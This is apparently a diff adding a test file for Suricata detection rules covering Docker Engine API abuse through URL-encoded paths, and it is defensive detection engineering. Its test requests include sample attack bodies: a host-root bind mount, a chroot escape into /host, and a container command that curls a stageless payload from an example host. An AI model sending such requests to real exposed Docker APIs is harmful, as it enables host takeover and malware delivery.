@@ -1,0 +1,256 @@
+# Docker Engine 27.5.1 accepted these encoded paths on 2026-12-11: container create, exec create, exec start
+# (/exec%2F<id>%2Fstart and /exec/<id>%2Fstart) and archive upload with an encoded path or ?path= value.
+# Suricata keeps %2F encoded in http.uri, so the rules match "/" or "%2f" between path segments.
+name: Published Docker rules - URL-encoded API path separators
+rule: 'alert http any any -> $HOME_NET 2375 (msg:"CYFAR ATTACK Docker API container create binds host root filesystem";  flow:to_server,established;  http.method; content:"POST";  http.uri; content:"create"; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)create(?:\?|$)/i";  http.request_body; content:"\"Binds\""; content:"\"/:/"; distance:0; within:30;  reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/self-blocking-docker-api-abuse-delivers-the-voidlink-ddos-for-hire-botnet.md;  classtype:attempted-admin; sid:1000231003; rev:4;  metadata:created_at 2026_05_28, updated_at 2026_12_11;)
+
+  alert http any any -> $HOME_NET 2375 (msg:"CYFAR ATTACK Docker API container create uses chroot for host-namespace escape";  flow:to_server,established;  http.method; content:"POST";  http.uri; content:"create"; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)create(?:\?|$)/i";  http.request_body; content:"\"chroot\""; content:"\"/host\""; distance:0; within:40;  reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/self-blocking-docker-api-abuse-delivers-the-voidlink-ddos-for-hire-botnet.md;  classtype:attempted-admin; sid:1000231004; rev:4;  metadata:created_at 2026_05_28, updated_at 2026_12_11;)
+
+  alert http $EXTERNAL_NET any -> $HOME_NET 2375 (msg:"CYFAR ATTACK Docker Engine API container create from external source";  flow:to_server,established;  http.method; content:"POST";  http.uri; content:"create"; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)create(?:\?|$)/i";  classtype:attempted-admin; priority:2; sid:1000231001; rev:4;  reference:url,docs.docker.com/engine/api/v1.47/; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/self-blocking-docker-api-abuse-delivers-the-voidlink-ddos-for-hire-botnet.md;  metadata:created_at 2026_05_28, updated_at 2026_12_11;)
+
+  alert http $EXTERNAL_NET any -> $HOME_NET 2375 (msg:"CYFAR ATTACK Docker Engine API exec/start from external source";  flow:to_server,established;  http.method; content:"POST";  http.uri; content:"exec"; content:"start"; distance:0; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?exec(?:\/|%2f)[^\/?]+(?:\/|%2f)start(?:\?|$)/i";  reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/self-blocking-docker-api-abuse-delivers-the-voidlink-ddos-for-hire-botnet.md;  classtype:attempted-admin; priority:2; sid:1000231002; rev:5;  metadata:created_at 2026_05_28, updated_at 2026_12_11;)
+
+  alert http $HOME_NET any -> $HOME_NET 2375 (msg:"CYFAR POLICY Docker Engine API container create from internal source";  flow:to_server,established;  http.method; content:"POST";  http.uri; content:"create"; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)create(?:\?|$)/i";  classtype:policy-violation; priority:4; sid:1000231011; rev:3;  reference:url,docs.docker.com/engine/api/v1.47/; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/self-blocking-docker-api-abuse-delivers-the-voidlink-ddos-for-hire-botnet.md;  metadata:created_at 2026_05_28, updated_at 2026_12_11;)
+
+  alert http $HOME_NET any -> $HOME_NET 2375 (msg:"CYFAR POLICY Docker Engine API exec/start from internal source";  flow:to_server,established;  http.method; content:"POST";  http.uri; content:"exec"; content:"start"; distance:0; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?exec(?:\/|%2f)[^\/?]+(?:\/|%2f)start(?:\?|$)/i";  reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/self-blocking-docker-api-abuse-delivers-the-voidlink-ddos-for-hire-botnet.md;  classtype:policy-violation; priority:4; sid:1000231012; rev:3;  metadata:created_at 2026_05_28, updated_at 2026_12_11;)
+
+  alert http $EXTERNAL_NET any -> $HOME_NET 2375 (msg:"CYFAR ATTACK Docker API archive upload into host-mounted path"; flow:established,to_server; http.method; content:"PUT"; http.uri; content:"archive"; fast_pattern; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)[^\/?]+(?:\/|%2f)archive\?(?:[^#]*&)?path=(?:\/|%2f)host(?:\/|%2f)/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/get-boated-docker-delivered-mirai-linked-malware-with-etherhiding-c2.md; classtype:attempted-admin; sid:1000262001; rev:2; metadata:created_at 2026_09_25, updated_at 2026_12_11;)
+
+  alert http $EXTERNAL_NET any -> $HOME_NET 2375 (msg:"CYFAR MALWARE Boatnet execution argument in Docker API request body"; flow:established,to_server; http.method; content:"POST"; http.uri; content:"containers"; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)/i"; http.request_body; content:"|e5 ba 94 e7 94 a8|-docker"; fast_pattern; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/get-boated-docker-delivered-mirai-linked-malware-with-etherhiding-c2.md; classtype:trojan-activity; sid:1000262002; rev:2; metadata:created_at 2026_09_25, updated_at 2026_12_11;)
+
+  alert http any any -> $HOME_NET 2375 (msg:"CYFAR MALWARE VShell stageless payload request in Docker API container command"; flow:to_server,established; http.method; content:"POST"; http.uri; content:"containers"; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)/i"; http.request_body; content:"/api/download/stageless"; fast_pattern; content:"Token:"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/highway-to-vshell-cpanel-cron-jobs-a-docker-upload-and-snowlight.md; classtype:trojan-activity; sid:1000898004; rev:3; metadata:created_at 2026_10_21, updated_at 2026_12_11, deployment Internal;)'
+tests:
+- name: create-external-encoded-upper
+  expected_sids:
+  - 1000231001
+  request:
+    method: POST
+    uri: /containers%2Fcreate
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Image": "alpine"}'
+- name: create-external-encoded-lower
+  expected_sids:
+  - 1000231001
+  request:
+    method: POST
+    uri: /containers%2fcreate
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Image": "alpine"}'
+- name: create-external-encoded-versioned
+  expected_sids:
+  - 1000231001
+  request:
+    method: POST
+    uri: /v1.47%2Fcontainers%2Fcreate
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Image": "alpine"}'
+- name: create-internal-encoded
+  expected_sids:
+  - 1000231011
+  request:
+    method: POST
+    uri: /containers%2Fcreate
+    host: 10.0.0.2:2375
+    client_ip: 10.0.0.5
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Image": "alpine"}'
+- name: create-host-root-bind-encoded
+  expected_sids:
+  - 1000231001
+  - 1000231003
+  request:
+    method: POST
+    uri: /containers%2Fcreate
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Image": "alpine", "HostConfig": {"Binds": ["/:/mnt"]}}'
+- name: create-chroot-host-encoded
+  expected_sids:
+  - 1000231001
+  - 1000231004
+  request:
+    method: POST
+    uri: /v1.47%2Fcontainers%2Fcreate
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Image": "alpine", "Cmd": ["chroot", "/host", "sh"], "HostConfig": {"Binds": ["/srv:/host"]}}'
+- name: exec-start-external-encoded-both
+  expected_sids:
+  - 1000231002
+  request:
+    method: POST
+    uri: /exec%2Fa3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7%2Fstart
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Detach": true}'
+- name: exec-start-external-encoded-versioned
+  expected_sids:
+  - 1000231002
+  request:
+    method: POST
+    uri: /v1.47%2Fexec%2Fa3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7%2Fstart
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Detach": true}'
+- name: exec-start-external-encoded-second-only
+  expected_sids:
+  - 1000231002
+  request:
+    method: POST
+    uri: /exec/a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7%2Fstart
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Detach": true}'
+- name: exec-start-internal-encoded
+  expected_sids:
+  - 1000231012
+  request:
+    method: POST
+    uri: /exec%2Fa3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7%2Fstart
+    host: 10.0.0.2:2375
+    client_ip: 10.0.0.5
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Detach": true}'
+- name: archive-host-path-path
+  expected_sids:
+  - 1000262001
+  request:
+    method: PUT
+    uri: /containers%2Fc1%2Farchive?path=/host/
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/x-tar
+    body: tarbytes
+- name: archive-host-path-query
+  expected_sids:
+  - 1000262001
+  request:
+    method: PUT
+    uri: /containers/c1/archive?path=%2Fhost%2F
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/x-tar
+    body: tarbytes
+- name: archive-host-path-both
+  expected_sids:
+  - 1000262001
+  request:
+    method: PUT
+    uri: /containers%2Fc1%2Farchive?path=%2Fhost%2F
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/x-tar
+    body: tarbytes
+- name: archive-host-path-param-before-path
+  expected_sids:
+  - 1000262001
+  request:
+    method: PUT
+    uri: /containers/c1/archive?noOverwriteDirNonDir=1&path=/host/
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/x-tar
+    body: tarbytes
+- name: boatnet-argument-encoded-create
+  expected_sids:
+  - 1000231001
+  - 1000262002
+  request:
+    method: POST
+    uri: /containers%2Fcreate
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Image": "alpine", "Cmd": ["sh", "-c", "./x 应用-docker"]}'
+- name: vshell-stageless-encoded-create
+  expected_sids:
+  - 1000231001
+  - 1000898004
+  request:
+    method: POST
+    uri: /containers%2Fcreate
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"Image": "alpine", "Cmd": ["sh", "-c", "curl -H ''Token: abc'' http://203.0.113.9/api/download/stageless"]}'
+- name: control-list-containers-encoded
+  expected_sids: []
+  request:
+    method: GET
+    uri: /containers%2Fjson?all=1
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+- name: control-exec-inspect-encoded
+  expected_sids: []
+  request:
+    method: GET
+    uri: /exec%2Fa3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7a3f9c1e2b4d5a6f7%2Fjson
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+- name: control-archive-non-host-path-encoded
+  expected_sids: []
+  request:
+    method: PUT
+    uri: /containers%2Fc1%2Farchive?path=%2Ftmp%2F
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/x-tar
+    body: tarbytes
+- name: control-unrelated-path-with-create-word
+  expected_sids: []
+  request:
+    method: POST
+    uri: /api/projects/create
+    host: 10.0.0.2:2375
+    client_ip: 198.51.100.10
+    port: 2375
+    headers:
+      Content-Type: application/json
+    body: '{"name": "x"}'
